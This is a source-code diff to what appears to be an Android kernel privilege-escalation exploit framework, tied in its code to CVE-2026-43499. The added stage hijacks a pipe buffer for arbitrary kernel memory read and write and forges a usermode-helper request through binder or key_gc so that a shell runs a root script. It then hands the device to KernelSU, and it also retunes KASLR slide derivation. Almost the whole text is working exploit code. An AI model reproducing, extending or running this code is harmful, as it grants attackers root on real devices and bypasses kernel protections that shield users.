@@ -35,7 +35,9 @@
 #include "support/fatal_error.hpp"
 #include "support/native_resource.hpp"
 #include "support/run_state.hpp"
+#include "support/pipe_rw.h"
 #include "support/trace_slide.h"
+#include "support/umh_core.h"
 #include "vrko/vrko_tag.h"
 
 #include <fcntl.h>
@@ -44,6 +46,7 @@
 #include <sys/mman.h>
 #include <sys/prctl.h>
 #include <sys/stat.h>
+#include <sys/syscall.h>
 #include <sys/sysmacros.h>
 #include <unistd.h>
 
@@ -763,8 +766,8 @@ namespace ghostlock::session::backend {
                      * every sample in a lower function vote for the 2 MB page
                      * BELOW the true base against each higher sibling; those
                      * cross-votes outnumbered the self-votes and both sampled
-                     * OnePlus boots voted 2 MB low. 64 KiB sits far above
-                     * these entry functions and far below any cross-pair.
+                     * OnePlus boots voted 2 MB low. 4 KiB sits above these
+                     * entry functions and far below any cross-pair.
                      *
                      * `phys_low21` is the physical misalignment folded into
                      * arm64 x23 (`slide & 0x1fffff`): the runtime IP includes
@@ -776,8 +779,13 @@ namespace ghostlock::session::backend {
                             static_cast<uintptr_t>(delta) &
                             ~static_cast<uintptr_t>(0x1fffffU);
                     const uint64_t residual = delta - static_cast<uint64_t>(base);
+                    /* The entry functions here are well under 4 KiB. A
+                     * 64 KiB window let samples from unrelated functions in
+                     * another 2 MiB region vote for that region's base (a
+                     * diting run collected 8 such votes against 0-7 for the
+                     * true base and aborted the trace slide). */
                     if (residual < static_cast<uint64_t>(phys_low21) ||
-                        residual - static_cast<uint64_t>(phys_low21) >= 0x10000ULL) {
+                        residual - static_cast<uint64_t>(phys_low21) >= 0x1000ULL) {
                         continue;
                     }
                     add(base);
@@ -1911,6 +1919,523 @@ namespace ghostlock::session::backend {
             return StageResult::Failed;
         }
 
+
+        /* --- the own-pipe carrier path of the KDP-safe stage ------------------
+         * docs/analysis/pipe-rw-carrier-plan.md. The legacy miscdevice carrier
+         * stays below as the fallback: this returns nullopt whenever the pipe
+         * cannot take over before any persistent state changed. */
+        bool umh_core_fill(const profile::UmhFacts &umh,
+                           const profile::UmhHostFacts &host,
+                           umh_core_facts *out) {
+            if (!umh.exec_work || !umh.work_func || !umh.sub_complete ||
+                !umh.sub_path || !umh.sub_argv || !umh.sub_envp ||
+                !umh.sub_wait || !umh.sub_init || !umh.sub_cleanup ||
+                !umh.comp_task_list || !host.symbol) {
+                return false;
+            }
+            *out = umh_core_facts{};
+            out->exec_work = *umh.exec_work;
+            out->work_func = *umh.work_func;
+            out->sub_complete = *umh.sub_complete;
+            out->sub_path = *umh.sub_path;
+            out->sub_argv = *umh.sub_argv;
+            out->sub_envp = *umh.sub_envp;
+            out->sub_wait = *umh.sub_wait;
+            out->sub_init = *umh.sub_init;
+            out->sub_cleanup = *umh.sub_cleanup;
+            out->comp_task_list = *umh.comp_task_list;
+            out->host.symbol = *host.symbol;
+            out->host.restorable = host.restorable.value_or(0);
+            const auto set = [&](int field, const std::optional<uint64_t> &value) {
+                if (value.has_value()) {
+                    out->host.has[field] = 1;
+                    out->host.original[field] = *value;
+                }
+            };
+            set(UMH_FIELD_FUNC, host.func);
+            set(UMH_FIELD_COMPLETE, host.complete);
+            set(UMH_FIELD_PATH, host.path);
+            set(UMH_FIELD_ARGV, host.argv);
+            set(UMH_FIELD_ENVP, host.envp);
+            set(UMH_FIELD_WAIT, host.wait);
+            set(UMH_FIELD_INIT, host.init);
+            set(UMH_FIELD_CLEANUP, host.cleanup);
+            return true;
+        }
+
+        int umh_pipe_read64(void *ctx, uint64_t addr, uint64_t *out) {
+            return pipe_rw_read64(static_cast<pipe_rw *>(ctx), addr, out) == 0
+                       ? 0
+                       : -1;
+        }
+
+        int umh_pipe_write64(void *ctx, uint64_t addr, uint64_t value) {
+            return pipe_rw_write64(static_cast<pipe_rw *>(ctx), addr, value) == 0
+                       ? 0
+                       : -1;
+        }
+
+        template <class M>
+        std::optional<StageResult> umh_stage_pipe(ExploitSession &session,
+                                                  VictimChain &chain) {
+            (void)chain;
+            const profile::TargetProfile &profile = session.profile;
+            const profile::UmhFacts &umh = profile.umh();
+            if (!profile.has_pipe() || !profile.has_umh()) return std::nullopt;
+            if (!support::page_free_run()) {
+                pr_info("umh pipe: page-free route unavailable; legacy carrier\n");
+                return std::nullopt;
+            }
+            if (!umh.delivery.entry_data.has_value() ||
+                !umh.delivery.value.has_value()) {
+                pr_info("umh pipe: no delivery oracle facts; legacy carrier\n");
+                return std::nullopt;
+            }
+            const auto scratch = profile.w1_scratch_image();
+            if (!scratch.has_value()) return std::nullopt;
+            constexpr uint64_t kArgvOff = 0x200;
+            constexpr uint64_t kCompOff = 0x300;
+            const uintptr_t kimage = kernel::KIMAGE_TEXT_BASE;
+            const auto data_alias = [&](uint64_t image_offset) -> uintptr_t {
+                return session.addresses.data_alias(
+                        kimage + static_cast<uintptr_t>(image_offset));
+            };
+            const uintptr_t link_base = static_cast<uintptr_t>(
+                    static_cast<int64_t>(kimage) + required(umh.text_base_delta));
+            const uintptr_t argv_alias = data_alias(*scratch + kArgvOff);
+            const uintptr_t comp_alias = data_alias(*scratch + kCompOff);
+            if (argv_alias == 0 || comp_alias == 0) return std::nullopt;
+
+            const bool lab_insert_only = [] {
+                const char *v = getenv("GHOSTLOCK_LAB_UMH_INSERT_ONLY");
+                return v != nullptr && v[0] == '1';
+            }();
+            const int32_t comm_wait_iters = [] {
+                const char *v = getenv("GHOSTLOCK_LAB_COMM_WAIT_ITERS");
+                const int n = v != nullptr ? atoi(v) : 0;
+                return n > 100 && n <= 3000 ? n : 100;
+            }();
+
+            uintptr_t slide = 0;
+            if (lab_insert_only) {
+                slide = 0;
+            } else if (session.addresses.has_runtime_slide()) {
+                slide = session.addresses.runtime_text_slide();
+            } else {
+                pr_info("umh pipe: no runtime slide; legacy carrier\n");
+                return std::nullopt;
+            }
+            const uintptr_t text_base = link_base + slide;
+
+            const profile::PipeFacts &pf = profile.pipe();
+            pipe_rw_facts facts{};
+            facts.anon_pipe_buf_ops = required(pf.anon_pipe_buf_ops);
+            facts.info_size = required(pf.info_size);
+            facts.info_alloc = required(pf.info_alloc);
+            facts.bufs = required(pf.bufs);
+            facts.head = required(pf.head);
+            facts.tail = required(pf.tail);
+            facts.buffer_size = required(pf.buffer_size);
+            facts.ring_bytes = required(pf.ring_bytes);
+            facts.buffer_page = required(pf.buffer_page);
+            facts.buffer_offset = required(pf.buffer_offset);
+            facts.buffer_len = required(pf.buffer_len);
+            facts.buffer_ops = required(pf.buffer_ops);
+            facts.buffer_flags = required(pf.buffer_flags);
+            facts.buffer_private = required(pf.buffer_private);
+            facts.struct_page_size = required(pf.struct_page_size);
+            facts.page_offset_base = required(pf.page_offset_base);
+            facts.vmemmap_start = required(pf.vmemmap_start);
+            facts.image_base = static_cast<uint64_t>(text_base);
+            facts.image_phys_load =
+                    static_cast<uint64_t>(session.addresses.phys_load());
+            facts.phys_offset =
+                    static_cast<uint64_t>(session.addresses.phys_offset);
+            facts.image_window = 0x4000000ULL;
+
+            pipe_rw prw{};
+            char perr[256] = {};
+            if (pipe_rw_prepare(&prw, &facts, perr, sizeof(perr)) != 0) {
+                pr_warning("umh pipe: prepare failed: %s; legacy carrier\n", perr);
+                pipe_rw_trace_off(&prw);
+                return std::nullopt;
+            }
+            pipe_rw_trace_off(&prw);
+            pr_info("umh pipe: pipe_info=0x%llx ring=0x%llx marker=0x%llx "
+                    "cands=%d ops=0x%llx\n",
+                    (unsigned long long)prw.pipe_info,
+                    (unsigned long long)prw.orig_bufs,
+                    (unsigned long long)prw.marker_va, prw.cand_count,
+                    (unsigned long long)prw.ops_va);
+
+            const std::string &root_script =
+                    config::runtime_config_snapshot().root_script_path;
+            if (root_script.empty()) {
+                pr_warning("umh pipe: runtime has no root-script path\n");
+                return StageResult::Failed;
+            }
+            {
+                support::UniqueFd check(
+                        open(root_script.c_str(), O_RDONLY | O_CLOEXEC));
+                if (!check.valid()) {
+                    pr_warning("umh pipe: root script unreadable path=%s errno=%d\n",
+                               root_script.c_str(), errno);
+                    return StageResult::Failed;
+                }
+            }
+            const std::string stage_marker =
+                    session.runtime.home_dir + "/.umh-stage-ok";
+            unlink(stage_marker.c_str());
+
+            support::UniqueFd master;
+            char dot[32] = {};
+            if (!lab_insert_only) {
+                master.reset(open("/dev/ptmx", O_RDWR | O_NOCTTY | O_CLOEXEC));
+                if (!master.valid()) {
+                    pr_warning("umh pipe: /dev/ptmx failed errno=%d\n", errno);
+                    return StageResult::Failed;
+                }
+                int32_t unlock = 0;
+                ioctl(master.get(), TIOCSPTLCK, &unlock);
+                int32_t ptn = 0;
+                ioctl(master.get(), TIOCGPTN, &ptn);
+                char pts[32] = {};
+                snprintf(pts, sizeof(pts), "/dev/pts/%d", ptn);
+                snprintf(dot, sizeof(dot), ". %s", pts);
+                if (strlen(dot) >= 16) {
+                    pr_warning("umh pipe: comm string '%s' exceeds TASK_COMM_LEN\n",
+                               dot);
+                    return StageResult::Failed;
+                }
+                const std::string script =
+                        umh_handoff::pty_wrapper(root_script, stage_marker);
+                if (write(master.get(), script.data(), script.size()) !=
+                    static_cast<ssize_t>(script.size())) {
+                    pr_warning("umh pipe: pty script write failed errno=%d\n",
+                               errno);
+                    return StageResult::Failed;
+                }
+            }
+
+            UmhCommTask comm_a;
+            UmhCommTask comm_b;
+            UmhCommTask comm_c;
+            attack::PerfProbe probe_a{};
+            const auto comm_body = [](UmhCommTask *slot, const char *name,
+                                      attack::PerfProbe *probe) {
+                prctl(PR_SET_NAME, name, 0, 0, 0);
+                attack::PerfProbe result = attack::perf_probe();
+                slot->task.store(result.task, std::memory_order_relaxed);
+                if (probe != nullptr) *probe = result;
+                slot->done.store(1, std::memory_order_release);
+                while (!slot->stop.load(std::memory_order_acquire)) usleep(20000);
+            };
+            std::thread ta;
+            std::thread tb;
+            std::thread tc;
+            const auto stop_threads = [&]() {
+                comm_a.stop.store(true);
+                comm_b.stop.store(true);
+                comm_c.stop.store(true);
+                if (ta.joinable()) ta.join();
+                if (tb.joinable()) tb.join();
+                if (tc.joinable()) tc.join();
+            };
+            if (!lab_insert_only) {
+                ta = std::thread(comm_body, &comm_a, "/system/bin/sh", &probe_a);
+                for (int32_t i = 0;
+                     i < comm_wait_iters &&
+                     comm_a.done.load(std::memory_order_acquire) == 0;
+                     i++) {
+                    usleep(20000);
+                }
+                if (comm_a.task.load(std::memory_order_relaxed) == 0) {
+                    pr_warning("umh pipe: perf could not find the /system/bin/sh "
+                               "task\n");
+                    stop_threads();
+                    return StageResult::Failed;
+                }
+                tb = std::thread(comm_body, &comm_b, "-c", nullptr);
+                tc = std::thread(comm_body, &comm_c, dot, nullptr);
+                for (int32_t i = 0; i < comm_wait_iters; i++) {
+                    if (comm_b.done.load(std::memory_order_acquire) != 0 &&
+                        comm_c.done.load(std::memory_order_acquire) != 0) {
+                        break;
+                    }
+                    usleep(20000);
+                }
+                if (comm_b.task.load(std::memory_order_relaxed) == 0 ||
+                    comm_c.task.load(std::memory_order_relaxed) == 0) {
+                    pr_warning("umh pipe: perf could not find a comm task\n");
+                    stop_threads();
+                    return StageResult::Failed;
+                }
+                uintptr_t perf_slide = 0;
+                if (umh_derive_slide(umh, probe_a, link_base,
+                                     slide & static_cast<uintptr_t>(0x1fffffU),
+                                     &perf_slide) &&
+                    (perf_slide & static_cast<uintptr_t>(~0x1fffffU)) !=
+                            (slide & static_cast<uintptr_t>(~0x1fffffU))) {
+                    pr_warning("umh pipe: trace slide 0x%zx disagrees with the "
+                               "perf vote 0x%zx\n",
+                               static_cast<size_t>(slide),
+                               static_cast<size_t>(perf_slide));
+                    stop_threads();
+                    return StageResult::Failed;
+                }
+            }
+            const uintptr_t comm_off = profile::task_comm_off();
+            uintptr_t path = 0;
+            uintptr_t arg0 = 0;
+            uintptr_t arg1 = 0;
+            uintptr_t arg2 = 0;
+            if (lab_insert_only) {
+                path = kernel::INIT_TASK + comm_off;
+                arg0 = path;
+                arg1 = path;
+                arg2 = path;
+            } else {
+                path = comm_a.task.load() + comm_off;
+                arg0 = path;
+                arg1 = comm_b.task.load() + comm_off;
+                arg2 = comm_c.task.load() + comm_off;
+            }
+
+            const profile::UmhHostFacts *host = nullptr;
+            const char *host_name = "";
+            if (umh.binder.symbol.has_value() && umh.binder.symbol.value() != 0) {
+                host = &umh.binder;
+                host_name = "binder";
+            } else if (umh.key_gc.symbol.has_value() &&
+                       umh.key_gc.symbol.value() != 0) {
+                host = &umh.key_gc;
+                host_name = "key_gc";
+            }
+            if (host == nullptr) {
+                pr_warning("umh pipe: no usable host in the profile\n");
+                stop_threads();
+                return StageResult::Failed;
+            }
+            umh_core_facts core{};
+            if (!umh_core_fill(umh, *host, &core)) {
+                pr_warning("umh pipe: host facts incomplete; legacy carrier\n");
+                stop_threads();
+                return std::nullopt;
+            }
+            pr_info("umh pipe: host=%s text_base=0x%016zx path=0x%016zx\n",
+                    host_name, text_base, path);
+
+            /* --- marker verification through the delivery oracle ------------
+             * A candidate page must read our magic through the sysctl entry
+             * before it becomes the pipe's ring. The probe leaves the entry
+             * pointing at the marker page; after the install the pipe restores
+             * it to the real sysctl_poolsize address. */
+            const uintptr_t delivery_target =
+                    data_alias(required(umh.delivery.entry_data));
+            const uintptr_t delivery_original =
+                    text_base + required(umh.delivery.value);
+            if (delivery_target == 0) {
+                pr_warning("umh pipe: delivery target unresolved\n");
+                stop_threads();
+                return std::nullopt;
+            }
+            int chosen = -1;
+            for (int c = 0; c < prw.cand_count && chosen < 0; c++) {
+                const uint64_t cand_va =
+                        pipe_rw_pfn_va(&prw.facts, prw.cand_pfn[c]);
+                if (cand_va == 0) continue;
+                *(volatile uint64_t *)(prw.marker + PIPE_RW_MAGIC_OFF) =
+                        PIPE_RW_MAGIC;
+                __sync_synchronize();
+                const memory::WriteRequest probe_request =
+                        memory::WriteRequest::make_value(
+                                delivery_target,
+                                cand_va + PIPE_RW_MAGIC_OFF);
+                if (!Cve2026_43499Policy::template attack_write<M>(
+                            session, probe_request, "umh pipe marker probe")) {
+                    continue;
+                }
+                for (int32_t poll = 0; poll < 100; poll++) {
+                    int32_t seen = 0;
+                    if (!read_delivery_sysctl(&seen)) break;
+                    if (static_cast<uint32_t>(seen) ==
+                        static_cast<uint32_t>(PIPE_RW_MAGIC)) {
+                        chosen = c;
+                        break;
+                    }
+                    usleep(200);
+                }
+            }
+            if (chosen < 0) {
+                pr_warning("umh pipe: marker probe verified no candidate "
+                           "(%d tried); legacy carrier\n", prw.cand_count);
+                const memory::WriteRequest restore =
+                        memory::WriteRequest::make_value(delivery_target,
+                                                         delivery_original);
+                (void) Cve2026_43499Policy::template attack_write<M>(
+                        session, restore, "umh pipe probe restore");
+                stop_threads();
+                master.reset();
+                return std::nullopt;
+            }
+            if (pipe_rw_select_candidate(&prw, chosen) != 0) {
+                stop_threads();
+                master.reset();
+                return std::nullopt;
+            }
+            pr_info("umh pipe: marker candidate %d verified va=0x%llx\n", chosen,
+                    (unsigned long long)prw.marker_va);
+
+            /* --- the one install write -------------------------------------- */
+            bool installed = false;
+            for (int32_t attempt = 1; attempt <= 3 && !installed; attempt++) {
+                const memory::WriteRequest install_request =
+                        memory::WriteRequest::make_value(
+                                pipe_rw_install_target(&prw), prw.marker_va);
+                const bool wrote = Cve2026_43499Policy::template parked_write<M>(
+                        session, install_request, "umh pipe install");
+                if (wrote && pipe_rw_probe(&prw)) {
+                    installed = true;
+                    break;
+                }
+                pr_warning("umh pipe: install attempt %d missed (wrote=%d)\n",
+                           attempt, wrote ? 1 : 0);
+            }
+            if (!installed) {
+                pr_warning("umh pipe: install failed; legacy carrier\n");
+                const memory::WriteRequest restore =
+                        memory::WriteRequest::make_value(delivery_target,
+                                                         delivery_original);
+                (void) Cve2026_43499Policy::template attack_write<M>(
+                        session, restore, "umh pipe install restore");
+                stop_threads();
+                master.reset();
+                return std::nullopt;
+            }
+            pipe_rw_marker_reset(&prw);
+            {
+                uint64_t back = 0;
+                if (pipe_rw_write64(&prw, delivery_target, delivery_original) != 0 ||
+                    pipe_rw_read64(&prw, delivery_target, &back) != 0 ||
+                    back != delivery_original) {
+                    pr_warning("umh pipe: sysctl restore failed\n");
+                }
+            }
+
+            /* --- the forged subprocess_info through the pipe --------------- */
+            const umh_core_io io{&prw, &umh_pipe_read64, &umh_pipe_write64};
+            if (umh_core_queue(&io, &core, text_base, path, arg0, arg1, arg2,
+                               argv_alias, comp_alias, 0) != 0) {
+                pr_warning("umh pipe: host patch failed; restoring\n");
+                umh_core_restore(&io, &core, text_base);
+                if (pipe_rw_restore(&prw) != 0) {
+                    pr_error("umh pipe: bufs restore failed; parking\n");
+                    for (;;) pause();
+                }
+                stop_threads();
+                master.reset();
+                return StageResult::Failed;
+            }
+            bool triggered = false;
+            if (strcmp(host_name, "binder") == 0) {
+                support::UniqueFd binder(open("/dev/binderfs/binder",
+                                              O_RDWR | O_CLOEXEC));
+                if (!binder.valid()) {
+                    binder.reset(open("/dev/binder", O_RDWR | O_CLOEXEC));
+                }
+                if (binder.valid()) {
+                    pr_info("umh pipe: binder trigger\n");
+                    binder.reset();
+                    triggered = true;
+                } else {
+                    pr_warning("umh pipe: no binder device errno=%d\n", errno);
+                }
+            } else if (strcmp(host_name, "key_gc") == 0) {
+                /* add_key + KEYCTL_REVOKE queues key_gc_work. */
+                const long key = syscall(SYS_add_key, "user", "ghostlock",
+                                         "x", 1, -2 /* KEY_SPEC_PROCESS_KEYRING */);
+                if (key >= 0) {
+                    pr_info("umh pipe: key_gc trigger key=%ld\n", key);
+                    (void) syscall(SYS_keyctl, 3 /* KEYCTL_REVOKE */, key, 0, 0,
+                                   0);
+                    triggered = true;
+                } else {
+                    pr_warning("umh pipe: add_key failed errno=%d\n", errno);
+                }
+            }
+            bool marker_seen = false;
+            if (triggered) {
+                for (int32_t i = 0; i < 300; i++) {
+                    if (access(stage_marker.c_str(), F_OK) == 0) {
+                        marker_seen = true;
+                        break;
+                    }
+                    if ((i % 50) == 0) {
+                        pr_info("[T+%.0fms] umh pipe: waiting for the helper "
+                                "marker\n", attack::timer_ms());
+                    }
+                    usleep(100000);
+                }
+            }
+            umh_core_restore(&io, &core, text_base);
+            if (pipe_rw_restore(&prw) != 0) {
+                pr_error("umh pipe: bufs restore failed; parking\n");
+                for (;;) pause();
+            }
+            stop_threads();
+            if (!marker_seen) {
+                master.reset();
+                pr_warning("umh pipe: no helper marker; host restored "
+                           "best-effort\n");
+                return StageResult::Failed;
+            }
+            pr_info("umh pipe: helper ran as root; marker=%s\n",
+                    stage_marker.c_str());
+            attack::timer_mark("umh helper ran");
+            HandoffPollPolicy handoff_policy;
+            const auto or_default = [](uint32_t value, uint32_t fallback) {
+                return value == 0 ? fallback : value;
+            };
+            handoff_policy.module_poll_attempts =
+                    or_default(profile.handoff_module_poll_attempts(), 30);
+            handoff_policy.module_poll_interval_ms =
+                    or_default(profile.handoff_module_poll_interval_ms(), 100);
+            handoff_policy.enforce_poll_attempts =
+                    or_default(profile.handoff_enforce_poll_attempts(), 200);
+            handoff_policy.enforce_poll_interval_ms =
+                    or_default(profile.handoff_enforce_poll_interval_ms(), 100);
+            const HandoffProbeResult handoff_result = handoff_probe_run(
+                    handoff_policy,
+                    config::runtime_config_snapshot().ksu_log_path);
+            const bool kernelsu_ready =
+                    handoff_result.ready() && handoff_result.enforce_ok;
+            if (handoff_result.enforce_ok) {
+                pr_info("enforce=1 (enforcing)\n");
+            } else {
+                pr_warning("enforce=0 (still permissive)\n");
+            }
+            if (kernelsu_ready) {
+                if (handoff_result.ksu_log_loaded || handoff_result.module_visible)
+                    pr_success("KernelSU ready\n");
+                else
+                    pr_success("root manager ready\n");
+                master.reset();
+                attack::timer_mark("handoff complete");
+                return StageResult::Done;
+            }
+            if (handoff_result.handoff_failed)
+                pr_error("handoff: the root manager did not become ready\n");
+            else if (handoff_result.ksu_log_failed)
+                pr_error("handoff: KernelSU module load failed\n");
+            else if (!handoff_result.ready())
+                pr_error("handoff: no root manager became ready\n");
+            else
+                pr_error("SELinux not restored (fixup or handoff incomplete); reboot before retrying\n");
+            master.reset();
+            attack::timer_mark("handoff incomplete");
+            return StageResult::Failed;
+        }
+
         /* W3 chain retry: park the previous rooted child on its command pipe so the
          * late-load stage can still start a root shell from it. */
         void park_retry_child(ExploitSession &session, VictimChain &chain,
@@ -2939,6 +3464,10 @@ namespace ghostlock::session::backend {
         if (session.profile.has_umh()) {
             pr_info("umh stage: profile carries the KDP-safe facts; credential stages "
                     "skipped\n");
+            if (auto pipe_result = umh_stage_pipe<M>(session, chain)) {
+                return *pipe_result;
+            }
+            pr_info("umh stage: pipe carrier unavailable; using the legacy carrier\n");
             return umh_stage<M>(session, chain);
         }
 
